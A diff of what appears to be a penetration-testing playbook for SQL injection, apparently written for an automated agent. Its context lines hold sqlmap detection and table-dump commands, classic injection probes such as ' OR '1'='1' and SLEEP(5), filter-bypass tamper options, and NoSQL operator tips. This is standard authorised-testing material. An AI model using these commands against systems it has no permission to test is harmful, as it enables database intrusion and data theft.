@@ -10,13 +10,13 @@ tags: [vuln_assess, exploitation]
 A param reaches a query; you see a SQL error, a boolean-differential (true≠false response), or a time delay on a payload. Also any login/search/id/sort param on a DB-backed app.
 
 ## Detect (tool-first, low-noise)
-Drive detection with sqlmap, not by eye — it covers boolean/error/union/time/stack + gives an evidence chain:
+Drive detection with sqlmap, not by eye - it covers boolean/error/union/time/stack + gives an evidence chain:
 ```bash
 sqlmap -u 'http://<t>/item?id=1' --batch --level 3 --risk 2 --random-agent | tee /tmp/sqlmap.txt
 # non-standard transport (JSON body / RSC / GraphQL / custom headers): save the full request, then:
 sqlmap -r /tmp/request.txt -p <param> --batch
 ```
-Then `sqlmap_parse` on the output. A single manual probe (`'`, `' OR '1'='1' -- -`, `1 AND SLEEP(5)`) is a confirm poke ONLY — never the detection method or a payload sweep by hand.
+Then `sqlmap_parse` on the output. A single manual probe (`'`, `' OR '1'='1' -- -`, `1 AND SLEEP(5)`) is a confirm poke ONLY - never the detection method or a payload sweep by hand.
 
 ## Decide
 - Error shown → error-based / UNION (fastest data). Get column count: `ORDER BY N` until it breaks; find the reflected column; fingerprint DB (`@@version`, `version()`, `sqlite_version()`).
@@ -49,7 +49,7 @@ sqlmap ... -D <db> --tables ; sqlmap ... -D <db> -T <tbl> --dump   # extract
 - **`sqlmap --tamper=apache`** for Apache MySQL/PHP apps; `--tamper=charencode` for ASP/ASP.NET.
 
 ### New injection vectors (2024)
-- **JSON/SOAP/GraphQL**: `sqlmap -r request.txt -p 'json.param'` — sqlmap 1.8+ auto-detects JSON/GraphQL params.
+- **JSON/SOAP/GraphQL**: `sqlmap -r request.txt -p 'json.param'` - sqlmap 1.8+ auto-detects JSON/GraphQL params.
 - **HTTP/2 request smuggling + SQLi**: Combine `smuggler` + `sqlmap` via `--proxy` for CL.TE/TE.CL desync.
 - **NoSQL injection (MongoDB)**: `$where`, `$regex`, `$ne`, `$gt` operators in query params. `nosqlmap` / `sqlmap --technique=U` (union) limited.
 
